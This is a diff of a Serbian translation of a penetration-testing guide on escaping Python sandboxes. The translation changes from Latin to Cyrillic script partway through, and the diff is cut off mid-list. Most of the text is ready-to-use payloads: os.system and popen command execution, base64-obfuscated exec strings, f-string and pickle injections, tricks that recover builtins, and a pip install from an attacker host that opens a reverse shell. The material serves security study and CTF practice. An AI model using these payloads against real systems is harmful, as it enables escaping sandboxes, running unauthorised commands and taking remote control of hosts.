@@ -1,17 +1,17 @@
-# Zaobilaženje Python sandboxova
+# <span class="translation-source-anchor" id="bypass-python-sandboxes"></span>Zaobilaženje Python sandbox okruženja
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-Ovo su neki trikovi za zaobilaženje zaštita Python sandboxa i izvršavanje proizvoljnih komandi.<sup>[[1]](#references)[[2]](#references)</sup>
+Evo nekoliko trikova za zaobilaženje zaštite Python sandbox okruženja i izvršavanje proizvoljnih komandi.<sup>[[1]](#references)[[2]](#references)</sup>
 
 {{#ref}}
 js2py-sandbox-escape-cve-2024-28397.md
 {{#endref}}
 
 
-## Biblioteke za izvršavanje komandi
+## <span class="translation-source-anchor" id="command-execution-libraries"></span>Biblioteke za izvršavanje komandi
 
-Prvo treba da saznate da li možete direktno da izvršite kod pomoću neke već uvezene biblioteke ili možete da uvezete neku od ovih biblioteka:
+Prvo treba da proverite da li možete direktno da izvršite kod pomoću neke već uvezene biblioteke ili da uvezete neku od ovih biblioteka:
 
 ```python
 os.system("ls")
@@ -46,21 +46,21 @@ execfile('/usr/lib/python2.7/os.py')
 system('ls')
 ```
 
-Zapamtite da funkcije _**open**_ i _**read**_ mogu biti korisne za **čitanje datoteka** unutar Python sandboxa i za pisanje **koda** koji možete **izvršiti** da biste **zaobišli** sandbox.
+Imajte na umu da funkcije _**open**_ i _**read**_ mogu biti korisne za **čitanje datoteka** unutar Python sandbox okruženja i za **pisanje koda** koji možete **izvršiti** da biste **zaobišli** sandbox okruženje.
 
 > [!CAUTION] > Funkcija **Python2 input()** omogućava izvršavanje Python koda pre nego što se program sruši.
 
-Python prvo pokušava da **učita biblioteke iz trenutnog direktorijuma** (sledeća komanda će prikazati odakle Python učitava module): `python3 -c 'import sys; print(sys.path)'`
+Python pokušava prvo da **učita biblioteke iz trenutnog direktorijuma** (sledeća komanda će prikazati odakle Python učitava module): `python3 -c 'import sys; print(sys.path)'`
 
-![Zaobilaženje Python sandboxa - biblioteke za izvršavanje komandi: Python prvo pokušava da učita biblioteke iz trenutnog direktorijuma (sledeća komanda će prikazati odakle Python učitava module...](<../../../images/image (559).png>)
+![Zaobilaženje Python sandbox okruženja – Biblioteke za izvršavanje komandi: Python pokušava prvo da učita biblioteke iz trenutnog direktorijuma (sledeća komanda će prikazati odakle Python učitava module...](<../../../images/image (559).png>)
 
-## Zaobilaženje pickle sandboxa pomoću podrazumevano instaliranih Python paketa
+## <span class="translation-source-anchor" id="bypass-pickle-sandbox-with-the-default-installed-python-packages"></span>Zaobilaženje pickle sandbox okruženja pomoću podrazumevano instaliranih Python paketa
 
-### Podrazumevani paketi
+### <span class="translation-source-anchor" id="default-packages"></span>Podrazumevani paketi
 
 Ovde možete pronaći **spisak unapred instaliranih** paketa: [https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html](https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html)\
-Imajte na umu da pomoću pickle-a možete naterati Python okruženje da **uveze proizvoljne biblioteke** instalirane na sistemu.\
-Na primer, sledeći pickle će prilikom učitavanja uvesti pip biblioteku kako bi je koristio:
+Imajte na umu da pomoću pickle objekta Python okruženje može da **uveze proizvoljne biblioteke** instalirane na sistemu.\
+Na primer, sledeći pickle će prilikom učitavanja uvesti biblioteku pip kako bi je koristio:
 
 ```python
 #Note that here we are importing the pip library so the pickle is created correctly
@@ -75,46 +75,46 @@ class P(object):
 print(base64.b64encode(pickle.dumps(P(), protocol=0)))
 ```
 
-Za više informacija o tome kako pickle funkcioniše pogledajte: [https://checkoway.net/musings/pickle/](https://checkoway.net/musings/pickle/).<sup>[[16]](#references)</sup>
+Više informacija o radu pickle-a potražite ovde: [https://checkoway.net/musings/pickle/](https://checkoway.net/musings/pickle/).<sup>[[16]](#references)</sup>
 
-### Pip paket
+### <span class="translation-source-anchor" id="pip-package"></span>Pip paket
 
-Trik koji je podelio **@isHaacK**
+Trik je podelio **@isHaacK**
 
-Ako imate pristup `pip` ili `pip.main()`, možete da instalirate proizvoljan paket i dobijete reverse shell pozivom:
+Ako imate pristup `pip`-u ili funkciji `pip.main()`, možete da instalirate proizvoljan paket i uspostavite povratnu ljusku pozivom:
 
 ```bash
 pip install http://attacker.com/Rerverse.tar.gz
 pip.main(["install", "http://attacker.com/Rerverse.tar.gz"])
 ```
 
-Možete preuzeti paket za kreiranje reverse shell-a ovde. Imajte na umu da pre korišćenja treba da ga **dekompresujete, izmenite `setup.py` i unesete svoju IP adresu za reverse shell**:
+Paket za kreiranje povratne ljuske možete da preuzmete ovde. Imajte na umu da pre upotrebe treba da ga **raspakujete, izmenite `setup.py` i unesete svoju IP adresu za povratnu ljusku**:
 
 {{#file}}
 Reverse.tar (1).gz
 {{#endfile}}
 
 > [!TIP]
-> Ovaj paket se zove `Reverse`. Međutim, posebno je napravljen tako da, kada izađete iz reverse shell-a, ostatak instalacije ne uspe, pa **na serveru neće ostati instaliran nijedan dodatni Python paket** kada završite.
+> Ovaj paket se zove `Reverse`. Međutim, posebno je napravljen tako da po izlasku iz povratne ljuske ostatak instalacije ne uspe, pa **na serveru neće ostati dodatni instalirani Python paket** kada odete.
 
-## Test za evaluaciju Python izraza
+## <span class="translation-source-anchor" id="python-expression-evaluation-probe"></span>Provera evaluacije Python izraza
 
-Kada se čini da se ulaz obrađuje kao Python izraz, bezopasan poziv funkcije `str()` može pomoći da potvrdite da se rezultat izvršava, a ne samo prikazuje doslovno. Prilagodite navodnike u skladu sa kontekstom injekcije:<sup>[[19]](#references)</sup>
+Kada izgleda da se unos obrađuje kao Python izraz, bezopasan poziv funkcije `str()` može pomoći da potvrdite da se rezultat izvršava, a ne prikazuje doslovno. Prilagodite navodnike okruženju u koje se vrši ubacivanje:<sup>[[19]](#references)</sup>
 
 ```python
 "+str(True)+"  # If True is printed, the expression was evaluated.
 ```
 
-Ne tretirajte ovu proveru kao dokaz da mogu da se izvršavaju proizvoljne naredbe ili komande operativnog sistema; sink možda podržava samo ograničeni jezik izraza.
+Nemojte ovu proveru samu po sebi smatrati dokazom da se mogu izvršavati proizvoljne naredbe ili komande operativnog sistema; mesto na kome se izraz obrađuje možda podržava samo ograničen jezik izraza.
 
-Povezane ulazne tačke na vebu: [server-side template injection](../../../pentesting-web/ssti-server-side-template-injection/README.md) i [deserialization](../../../pentesting-web/deserialization/README.md).
+Povezane ulazne tačke veb-aplikacija: [ubacivanje predložaka na strani servera](../../../pentesting-web/ssti-server-side-template-injection/README.md) i [deserijalizacija](../../../pentesting-web/deserialization/README.md).
 
-## Eval-ing Python kod
+## <span class="translation-source-anchor" id="eval-ing-python-code"></span>Евалуација Python кода
 
 > [!WARNING]
-> Imajte u vidu da exec podržava višelinijske stringove i „;“, ali eval ne (proverite walrus operator)
+> Имајте на уму да exec прихвата вишелинијске ниске и „;“, али eval не (проверите walrus оператор).
 
-Ako su određeni znakovi zabranjeni, možete koristiti **hex/octal/B64** reprezentaciju da biste **zaobišli** ograničenje:
+Ако су одређени знакови забрањени, можете користити **хексадецимални/октални/B64** приказ да бисте **заобишли** ограничење:
 
 ```python
 exec("print('RCE'); __import__('os').system('ls')") #Using ";"
@@ -137,9 +137,9 @@ exec('X19pbXBvcnRfXygnb3MnKS5zeXN0ZW0oJ2xzJyk='.decode("base64")) #Only python2
 exec(__import__('base64').b64decode('X19pbXBvcnRfXygnb3MnKS5zeXN0ZW0oJ2xzJyk='))
 ```
 
-### Mesta za ponovnu evaluaciju f-stringova
+### <span class="translation-source-anchor" id="f-string-re-evaluation-sinks"></span>Потенцијалне тачке за поновну евалуацију f-ниски
 
-Druga, ali veoma česta greška je **ubacivanje podataka pod kontrolom napadača u string, a zatim evaluacija tog stringa kao f-stringa**. Ovo **nije** Jinja/SSTI; sam Python interpreter izvršava sve što se nađe unutar `{...}` tokom drugog koraka evaluacije:<sup>[[10]](#references)</sup>
+Друга, али веома честа грешка је **убацивање података под контролом нападача у ниску, а затим њено тумачење као f-ниске**. Ово **није** Jinja/SSTI; сам Python интерпретатор извршава све што се налази унутар `{...}` током другог корака евалуације:<sup>[[10]](#references)</sup>
 
 ```python
 def template(first, last, gender):
@@ -157,26 +157,26 @@ eval(f"f'''{s}'''")
 # '5'
 ```
 
-Dakle, ako su vitičaste zagrade, navodnici, tačke, donje crte i oble zagrade dozvoljeni, payload kao što je sledeći obično omogućava izvršavanje komandi:
+Дакле, ако су витичасте заграде, наводници, тачке, доње црте и заграде дозвољени, корисни терет попут следећег обично омогућава извршавање команди:
 
 ```python
 {__import__("os").popen("id").read()}
 ```
 
-Ako se razmaci ili shell metaznakovi filtriraju, umotajte komandu u Base64 i dekodirajte je unutar izraza:
+Ако се филтрирају размаци или метазнакови љуске, ставите команду у Base64 и декодирајте је унутар израза:
 
 ```python
 {__import__("os").popen(__import__("base64").b64decode("aWQK").decode()).read()}
 ```
 
-Korisni obrasci za traženje:
+Корисни обрасци за тражење:
 
 - `eval(f"f'''{user_input}'''")`
 - `eval(f'f"{user_input}"')`
-- Kod koji pravi predložak s korisničkim podacima, a zatim poziva `eval`, `exec` ili `compile` nad ponovo izgrađenim stringom
-- XML/JSON rukovaoci koji pomoću regexa proveravaju znakove, ali i dalje dozvoljavaju `{}` i navodnike
+- Код који прави шаблон са корисничким подацима, а затим позива `eval`, `exec` или `compile` над поново састављеном ниском
+- Обрађивачи XML-а/JSON-а који регуларним изразима проверавају знакове, али и даље дозвољавају `{}` и наводнике
 
-Ako je sink iza Flask endpointa koji parsira sirovi XML/bytes iz `request.data`, imajte na umu da `curl -d` podrazumevano koristi `application/x-www-form-urlencoded`, zbog čega `request.data` može ostati prazan. Umesto toga koristite **ne-form** tip sadržaja:
+Ако је тачка за извршавање иза Flask крајње тачке која анализира необрађени XML/бајтове из `request.data`, имајте на уму да `curl -d` подразумевано користи `application/x-www-form-urlencoded`, због чега `request.data` може бити празан. Уместо тога користите тип садржаја који **није формуларски** :
 
 ```bash
 curl http://127.0.0.1:54321/addPatient \
@@ -185,7 +185,7 @@ curl http://127.0.0.1:54321/addPatient \
   -d '<patient><firstname>a</firstname><lastname>b</lastname><sender_app>app</sender_app><timestamp>1</timestamp><birth_date>01/01/2000</birth_date><gender>{2+3}</gender></patient>'
 ```
 
-### Druge biblioteke koje omogućavaju evaluaciju Python koda
+### <span class="translation-source-anchor" id="other-libraries-that-allow-to-eval-python-code"></span>Друге библиотеке које омогућавају евалуацију Python кода
 
 ```python
 #Pandas
@@ -201,15 +201,15 @@ df.query("@pd.read_pickle('http://0.0.0.0:6334/output.exploit')")
 df.query("@pd.annotations.__class__.__init__.__globals__['__builtins__']['eval']('print(1)')")
 ```
 
-Takođe pogledajte bekstvo iz sandboxovanog evaluatora u generatorima PDF-ova iz stvarnog sveta:
+Погледајте и стварни пример бекства из изолованог евалуатора у генераторима PDF-а:
 
-- Evaluacija izraza sa trostrukim uglastim zagradama [[[...]]] u ReportLab/xhtml2pdf → RCE (CVE-2023-33733). Zloupotrebljava rl_safe_eval da bi pristupio function.__globals__ i os.system iz evaluiranih atributa (na primer, boje fonta) i vraća validnu vrednost kako bi renderovanje ostalo stabilno.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
+- Евалуација израза са троструким угластим заградама у ReportLab/xhtml2pdf [[[...]]] → RCE (CVE-2023-33733). Злоупотребљава rl_safe_eval да би приступио __globals__ функције и os.system преко евалуираних атрибута (на пример, боје фонта), а враћа важећу вредност како би приказивање остало стабилно.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
 
 {{#ref}}
 reportlab-xhtml2pdf-triple-brackets-expression-evaluation-rce-cve-2023-33733.md
 {{#endref}}
 
-## Operatorи i kratki trikovi
+## <span class="translation-source-anchor" id="operators-and-short-tricks"></span>Оператори и кратки трикови
 
 ```python
 # walrus operator allows generating variable inside a list
@@ -220,13 +220,13 @@ reportlab-xhtml2pdf-triple-brackets-expression-evaluation-rce-cve-2023-33733.md
 ## This is very useful for code injected inside "eval" as it doesn't support multiple lines or ";"
 ```
 
-## Strukturno uparivanje obrazaca kao implicitno čitanje atributa
+## <span class="translation-source-anchor" id="structural-pattern-matching-as-an-implicit-attribute-read"></span>Упаривање структурних образаца као имплицитно читање атрибута
 
-U Pythonu 3.10+, obrazac klase najpre proverava `isinstance(subject, Class)`. Kod pozicionog obrasca, Python mapira pozicije pomoću `Class.__match_args__` i interno čita te atribute sa objekta subject.<sup>[[18]](#references)</sup>
+У Python-у 3.10 и новијим верзијама, образац класе најпре проверава `isinstance(subject, Class)`. За позициони образац, Python мапира позиције преко `Class.__match_args__` и интерно чита те атрибуте са објекта.<sup>[[18]](#references)</sup>
 
-AST filter koji odbacuje samo čitanja `ast.Attribute` ili pozive `getattr()` može da ne prepozna ovu putanju `ast.MatchClass`. Za to je potrebno da `match/case` bude dozvoljen i da se koristi odgovarajuća klasa čiji `__match_args__` može da se menja; ovo nije bypass ako je objekat koji se proverava umotan u proxy koji sprovodi isto ograničenje.<sup>[[17]](#references)</sup>
+AST филтер који одбацује само читања `ast.Attribute` или позиве `getattr()` може да превиди овај пут преко `ast.MatchClass`. За ово је потребно да `match/case` буде дозвољен и да постоји одговарајућа класа чији се `__match_args__` може изменити; ово није заобилажење ако је испитивани објекат обавијен посредником који примењује исто ограничење.<sup>[[17]](#references)</sup>
 
-Na primer, `namedtuple()` može da obezbedi promenljivu klasu čak i kada izloženi `builtins` ne sadrže `__build_class__`. Ako se filtriraju doslovni dunder stringovi, sastavite ime tokom izvršavanja. Obrazac ispod preuzima `__reduce_ex__` bez čitanja pomoću atributne sintakse koju je uneo korisnik; u opisanom sandboxu, protokol 4 je kao prvi element recepta za rekonstrukciju vratio pravu Python funkciju `copyreg.__newobj__`.<sup>[[17]](#references)</sup>
+На пример, `namedtuple()` може да обезбеди променљиву класу чак и када изложеним уграђеним функцијама недостаје `__build_class__`. Ако се филтрирају дословни низови са двоструким доњим цртама, саставите име током извршавања. Образац у наставку преузима `__reduce_ex__` без читања преко синтаксе атрибута унетог кода; у пријављеном изолованом окружењу, протокол 4 је као први елемент рецепта за реконструкцију вратио праву Python функцију `copyreg.__newobj__`.<sup>[[17]](#references)</sup>
 
 ```python
 from collections import namedtuple
@@ -242,7 +242,7 @@ match Record(1):
 print(function)  # <function __newobj__ ...>
 ```
 
-Drugi obrazac klase mora da odgovara toj stvarnoj funkciji pre nego što može da pročita `__globals__`. Prijavljena zamena `_safe_type()` vratila je **promenljivi proxy tipa funkcije** za `type(lambda: None)`, koji je ipak prošao proveru instance funkcije. Samo uz takvo nebezbedno ponašanje proxy-ja, sledeći nastavak može da otkrije originalni rečnik `__builtins__` i njegov unos `__import__`; stvarni nepromenljivi tip funkcije ne može se menjati na ovaj način. Pogledajte [oporavak builtins](#builtins) za naredne primitive za import i izvršavanje komandi.<sup>[[17]](#references)</sup>
+Други образац класе мора да се подудара са том правом функцијом да би могао да прочита `__globals__`. Пријављена замена `_safe_type()` вратила је **прокси типа променљиве функције** за `type(lambda: None)` који је ипак прошао проверу инстанце функције. Само помоћу таквог небезбедног понашања проксија, следећи наставак може да открије оригинални речник `__builtins__` и његов унос `__import__`; прави, непроменљиви тип функције не може да се измени на овај начин. Погледајте [опоравак builtins-а](#builtins) за наредне примитиве за увоз и извршавање команди.<sup>[[17]](#references)</sup>
 
 ```python
 FunctionProxy = type(lambda: None)  # vulnerable sandbox's replacement type()
@@ -253,9 +253,9 @@ match function:
         importer = real_builtins[dunder("import")]
 ```
 
-## Zaobilaženje zaštita pomoću enkodiranja (UTF-7)
+## <span class="translation-source-anchor" id="bypassing-protections-through-encodings-utf-7"></span>Заобилажење заштита помоћу кодирања (UTF-7)
 
-U [**ovom prikazu**](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy) UFT-7 se koristi za učitavanje i izvršavanje proizvoljnog Python koda unutar prividnog sandbox-a:<sup>[[11]](#references)</sup>
+У [**овом тексту**](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy) UFT-7 се користи за учитавање и извршавање произвољног Python кода унутар привидног sandbox окружења:<sup>[[11]](#references)</sup>
 
 ```python
 assert b"+AAo-".decode("utf_7") == "\n"
@@ -268,13 +268,13 @@ def f(x):
 """.lstrip()
 ```
 
-Moguće ga je zaobići i pomoću drugih kodiranja, npr. `raw_unicode_escape` i `unicode_escape`.
+Могуће је заобићи заштиту и помоћу других кодирања, нпр. `raw_unicode_escape` и `unicode_escape`.
 
-## Izvršavanje u Pythonu bez poziva
+## <span class="translation-source-anchor" id="python-execution-without-calls"></span>Извршавање Python-а без позива
 
-Ako se nalazite u Python sandboxu koji **ne dozvoljava pozive**, i dalje postoje načini da **izvršite proizvoljne funkcije, kod** i **komande**.
+Ако сте у Python затвору који **вам не дозвољава да позивате функције**, и даље постоје начини да **извршите произвољне функције и код** и **команде**.
 
-### RCE pomoću [decorators](https://docs.python.org/3/glossary.html#term-decorator)
+### <span class="translation-source-anchor" id="rce-with-decorators"></span>RCE помоћу [декоратора](https://docs.python.org/3/glossary.html#term-decorator)
 
 ```python
 # From https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/
@@ -298,13 +298,13 @@ X = exec(X)
 class _:pass
 ```
 
-### RCE kreiranjem objekata i preopterećenjem
+### <span class="translation-source-anchor" id="rce-creating-objects-and-overloading"></span>RCE прављењем објеката и преоптерећењем
 
-Ako možete **deklarisati klasu** i **napraviti objekat** te klase, možete **napisati/prepisati različite metode** koje se mogu **aktivirati** **bez potrebe da ih direktno pozivate**.
+Ако можете да **декларишете класу** и **направите објекат** те класе, могли бисте да **напишете или замените различите методе** које могу да буду **покренуте** **без** **потребе да их директно позивате**.
 
-#### RCE sa prilagođenim klasama
+#### <span class="translation-source-anchor" id="rce-with-custom-classes"></span>RCE помоћу прилагођених класа
 
-Možete izmeniti neke **metode klase** (_prepisivanjem postojećih metoda klase ili kreiranjem nove klase_) tako da **izvršavaju proizvoljan kod** kada se **aktiviraju**, bez direktnog pozivanja.
+Можете да измените неке **методе класе** (_тако што ћете заменити постојеће методе класе или направити нову класу_) како би оне **извршавале произвољан код** када се **покрену** , без њиховог директног позивања.
 
 ```python
 # This class has 3 different ways to trigger RCE without directly calling any function
@@ -356,9 +356,9 @@ __ior__ (k |= 'import os; os.system("sh")')
 __ixor__ (k ^= 'import os; os.system("sh")')
 ```
 
-#### Kreiranje objekata pomoću [metaklasa](https://docs.python.org/3/reference/datamodel.html#metaclasses)
+#### <span class="translation-source-anchor" id="crating-objects-with-metaclasses"></span>Kreiranje objekata pomoću [metaklasa](https://docs.python.org/3/reference/datamodel.html#metaclasses)
 
-Ključna stvar koju nam metaklase omogućavaju jeste da **napravimo instancu klase bez direktnog pozivanja konstruktora**, tako što ćemo kreirati novu klasu kojoj je ciljna klasa metaklasa.<sup>[[15]](#references)</sup>
+Кључна ствар коју нам метакласе омогућавају јесте да **направимо инстанцу класе без директног позивања конструктора** , тако што ћемо направити нову класу чија је метакласа циљна класа.<sup>[[15]](#references)</sup>
 
 ```python
 # Code from https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/ and fixed
@@ -375,9 +375,9 @@ Sub['import os; os.system("sh")']
 ## You can also use the tricks from the previous section to get RCE with this object
 ```
 
-#### Kreiranje objekata pomoću izuzetaka
+#### <span class="translation-source-anchor" id="creating-objects-with-exceptions"></span>Прављење објеката помоћу изузетака
 
-Kada se **izuzetak pokrene**, objekat klase **Exception** se **kreira** bez potrebe da direktno pozovete konstruktor (trik koji je otkrio [**@\_nag0mez**](https://mobile.twitter.com/_nag0mez)):
+Када се **покрене изузетак** , објекат **Exception** се **направи** без потребе да директно позивате конструктор (трик од [**@\_nag0mez**](https://mobile.twitter.com/_nag0mez)):
 
 ```python
 class RCE(Exception):
@@ -399,7 +399,7 @@ except Klecko as k:
 ## You can also use the tricks from the previous section to get RCE with this object
 ```
 
-### Još RCE
+### <span class="translation-source-anchor" id="more-rce"></span>Још RCE техника
 
 ```python
 # From https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/
@@ -423,7 +423,7 @@ __builtins__.__import__ = X
 {}[1337]
 ```
 
-### Čitanje datoteke pomoću builtins help & license
+### <span class="translation-source-anchor" id="read-file-with-builtins-help--license"></span>Читање датотека помоћу builtins-а help и license
 
 ```python
 __builtins__.__dict__["license"]._Printer__filenames=["flag"]
@@ -434,26 +434,26 @@ with (a as b):
     pass
 ```
 
-## Ugrađene funkcije
+## <span class="translation-source-anchor" id="builtins"></span>Уграђене функције
 
-- [**Ugrađene funkcije u python2**](https://docs.python.org/2/library/functions.html)
-- [**Ugrađene funkcije u python3**](https://docs.python.org/3/library/functions.html)
+- [**Уграђене функције Python-а 2**](https://docs.python.org/2/library/functions.html)
+- [**Уграђене функције Python-а 3**](https://docs.python.org/3/library/functions.html)
 
-Ako možete da pristupite objektu **`__builtins__`**, možete da uvezete biblioteke (imajte na umu da ovde možete da koristite i neki drugi prikaz stringa, kao što je prikazano u prethodnom odeljku):
+Ако можете да приступите објекту **`__builtins__`** , можете да увезете библиотеке (имајте на уму да овде можете да употребите и други приказ стринга приказан у последњем одељку):
 
 ```python
 __builtins__.__import__("os").system("ls")
 __builtins__.__dict__['__import__']("os").system("ls")
 ```
 
-### Bez ugrađenih funkcija
+### <span class="translation-source-anchor" id="no-builtins"></span>Без уграђених функција
 
-Kada nemate `__builtins__`, nećete moći ništa da uvezete, niti čak da čitate ili upisujete datoteke, jer **sve globalne funkcije** (kao što su `open`, `import`, `print`...) **nisu učitane**.\
-Međutim, **Python podrazumevano učitava mnogo modula u memoriju**. Ovi moduli mogu delovati bezazleno, ali neki od njih **takođe uvoze opasne** funkcionalnosti kojima se može pristupiti radi postizanja čak i **arbitrary code execution**.<sup>[[4]](#references)[[5]](#references)</sup>
+Када немате `__builtins__`, нећете моћи ништа да увезете, нити чак да читате или уписујете датотеке, јер **све глобалне функције** (као што су `open`, `import`, `print`...) **нису учитане**.\
+Међутим, **Python подразумевано увози много модула у меморију**. Ови модули могу деловати безопасно, али неки од њих **такође увозе опасне** функције које се у њима могу искористити чак и за **произвољно извршавање кода**.<sup>[[4]](#references)[[5]](#references)</sup>
 
-U sledećim primerima možete videti kako da **zloupotrebite** neke od ovih „**bezazlenih**“ učitanih modula da biste **pristupili** **opasnim** **funkcionalnostima** u njima.
+У следећим примерима можете видети како да **злоупотребите** неке од ових учитаних „**безопасних**“ модула да бисте **приступили** **опасним** **функционалностима** у њима.
 
-**Python2**
+**Python 2**
 
 ```python
 #Try to reload __builtins__
@@ -476,7 +476,7 @@ import __builtin__
 get_flag.__globals__['__builtins__']['__import__']("os").system("ls")
 ```
 
-#### Python3
+#### <span class="translation-source-anchor" id="python3"></span>Python 3
 
 ```python
 # Obtain builtins from a globally defined function
@@ -497,9 +497,9 @@ get_flag.__globals__['__builtins__']
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "builtins" in x.__init__.__globals__ ][0]["builtins"]
 ```
 
-[**Ispod se nalazi veća funkcija**](#recursive-search-of-builtins-globals) za pronalaženje desetina/**stotina** **mesta** na kojima možete pronaći **builtins**.
+[**У наставку је већа функција**](#recursive-search-of-builtins-globals) за проналажење десетина/**стотина** **места** на којима можете пронаћи **уграђене функције**.
 
-#### Python2 i Python3
+#### <span class="translation-source-anchor" id="python2-and-python3"></span>Python 2 и Python 3
 
 ```python
 # Recover __builtins__ and make everything easier
@@ -507,7 +507,7 @@ __builtins__= [x for x in (1).__class__.__base__.__subclasses__() if x.__name__ 
 __builtins__["__import__"]('os').system('ls')
 ```
 
-### Payload-i za builtins
+### <span class="translation-source-anchor" id="builtins-payloads"></span>Подаци за уграђене функције
 
 ```python
 # Possible payloads once you have found the builtins
@@ -517,9 +517,9 @@ __builtins__["__import__"]("os").system("ls")
 # See them below
 ```
 
-## Globalne i lokalne promenljive
+## <span class="translation-source-anchor" id="globals-and-locals"></span>Глобални и локални опсези
 
-Provera **`globals`** i **`locals`** dobar je način da saznate čemu možete pristupiti.
+Провера **`globals`** и **`locals`** је добар начин да сазнате чему можете да приступите.
 
 ```python
 >>> globals()
@@ -545,15 +545,15 @@ class_obj.__init__.__globals__
 [<class '_frozen_importlib._ModuleLock'>, <class '_frozen_importlib._DummyModuleLock'>, <class '_frozen_importlib._ModuleLockManager'>, <class '_frozen_importlib.ModuleSpec'>, <class '_frozen_importlib_external.FileLoader'>, <class '_frozen_importlib_external._NamespacePath'>, <class '_frozen_importlib_external._NamespaceLoader'>, <class '_frozen_importlib_external.FileFinder'>, <class 'zipimport.zipimporter'>, <class 'zipimport._ZipImportResourceReader'>, <class 'codecs.IncrementalEncoder'>, <class 'codecs.IncrementalDecoder'>, <class 'codecs.StreamReaderWriter'>, <class 'codecs.StreamRecoder'>, <class 'os._wrap_close'>, <class '_sitebuiltins.Quitter'>, <class '_sitebuiltins._Printer'>, <class 'types.DynamicClassAttribute'>, <class 'types._GeneratorWrapper'>, <class 'warnings.WarningMessage'>, <class 'warnings.catch_warnings'>, <class 'reprlib.Repr'>, <class 'functools.partialmethod'>, <class 'functools.singledispatchmethod'>, <class 'functools.cached_property'>, <class 'contextlib._GeneratorContextManagerBase'>, <class 'contextlib._BaseExitStack'>, <class 'sre_parse.State'>, <class 'sre_parse.SubPattern'>, <class 'sre_parse.Tokenizer'>, <class 're.Scanner'>, <class 'rlcompleter.Completer'>, <class 'dis.Bytecode'>, <class 'string.Template'>, <class 'cmd.Cmd'>, <class 'tokenize.Untokenizer'>, <class 'inspect.BlockFinder'>, <class 'inspect.Parameter'>, <class 'inspect.BoundArguments'>, <class 'inspect.Signature'>, <class 'bdb.Bdb'>, <class 'bdb.Breakpoint'>, <class 'traceback.FrameSummary'>, <class 'traceback.TracebackException'>, <class '__future__._Feature'>, <class 'codeop.Compile'>, <class 'codeop.CommandCompiler'>, <class 'code.InteractiveInterpreter'>, <class 'pprint._safe_key'>, <class 'pprint.PrettyPrinter'>, <class '_weakrefset._IterationGuard'>, <class '_weakrefset.WeakSet'>, <class 'threading._RLock'>, <class 'threading.Condition'>, <class 'threading.Semaphore'>, <class 'threading.Event'>, <class 'threading.Barrier'>, <class 'threading.Thread'>, <class 'subprocess.CompletedProcess'>, <class 'subprocess.Popen'>]
 ```
 
-[**Ispod je veća funkcija**](#recursive-search-of-builtins-globals) za pronalaženje desetina/**stotina** **mesta** na kojima možete pronaći **globals**.
+[**У наставку је већа функција**](#recursive-search-of-builtins-globals) за проналажење десетина/**стотина** **места** на којима можете пронаћи **глобалне опсеге**.
 
-## Otkrivanje proizvoljnog izvršavanja
+## <span class="translation-source-anchor" id="discover-arbitrary-execution"></span>Откривање произвољног извршавања
 
-Ovde želim da objasnim kako lako otkriti **još opasnih učitanih funkcionalnosti** i predložiti pouzdanije exploit-e.
+Овде желим да објасним како лако открити **још опасних учитаних функционалности** и предложити поузданије експлоите.
 
-#### Pristup podklasama pomoću bypass-a
+#### <span class="translation-source-anchor" id="accessing-subclasses-with-bypasses"></span>Приступ поткласама уз заобилазна решења
 
-Jedan od najosetljivijih delova ove tehnike jeste mogućnost **pristupa osnovnim podklasama**. U prethodnim primerima to je urađeno pomoću `''.__class__.__base__.__subclasses__()`, ali postoje **i drugi mogući načini**:
+Један од најосетљивијих делова ове технике јесте могућност **приступа основним поткласама**. У претходним примерима то је урађено помоћу `''.__class__.__base__.__subclasses__()`, али постоје и **други могући начини**:
 
 ```python
 #You can access the base from mostly anywhere (in regular conditions)
@@ -583,22 +583,22 @@ defined_func.__class__.__base__.__subclasses__()
 (''|attr('\x5f\x5fclass\x5f\x5f')|attr('\x5f\x5fmro\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')(1)|attr('\x5f\x5fsubclasses\x5f\x5f')()|attr('\x5f\x5fgetitem\x5f\x5f')(132)|attr('\x5f\x5finit\x5f\x5f')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('popen'))('cat+flag.txt').read()
 ```
 
-### Pronalaženje opasnih biblioteka
+### <span class="translation-source-anchor" id="finding-dangerous-libraries-loaded"></span>Проналажење учитаних опасних библиотека
 
-Na primer, znajući da je pomoću biblioteke **`sys`** moguće **importovati proizvoljne biblioteke**, možete pretražiti sve **učitane module koji su u sebi importovali sys**:
+На пример, пошто је познато да библиотека **`sys`** омогућава **увоз произвољних библиотека**, можете потражити све **учитане модуле који су у себи увезли sys**:
 
 ```python
 [ x.__name__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "sys" in x.__init__.__globals__ ]
 ['_ModuleLock', '_DummyModuleLock', '_ModuleLockManager', 'ModuleSpec', 'FileLoader', '_NamespacePath', '_NamespaceLoader', 'FileFinder', 'zipimporter', '_ZipImportResourceReader', 'IncrementalEncoder', 'IncrementalDecoder', 'StreamReaderWriter', 'StreamRecoder', '_wrap_close', 'Quitter', '_Printer', 'WarningMessage', 'catch_warnings', '_GeneratorContextManagerBase', '_BaseExitStack', 'Untokenizer', 'FrameSummary', 'TracebackException', 'CompletedProcess', 'Popen', 'finalize', 'NullImporter', '_HackedGetData', '_localized_month', '_localized_day', 'Calendar', 'different_locale', 'SSLObject', 'Request', 'OpenerDirector', 'HTTPPasswordMgr', 'AbstractBasicAuthHandler', 'AbstractDigestAuthHandler', 'URLopener', '_PaddedFile', 'CompressedValue', 'LogRecord', 'PercentStyle', 'Formatter', 'BufferingFormatter', 'Filter', 'Filterer', 'PlaceHolder', 'Manager', 'LoggerAdapter', '_LazyDescr', '_SixMetaPathImporter', 'MimeTypes', 'ConnectionPool', '_LazyDescr', '_SixMetaPathImporter', 'Bytecode', 'BlockFinder', 'Parameter', 'BoundArguments', 'Signature', '_DeprecatedValue', '_ModuleWithDeprecations', 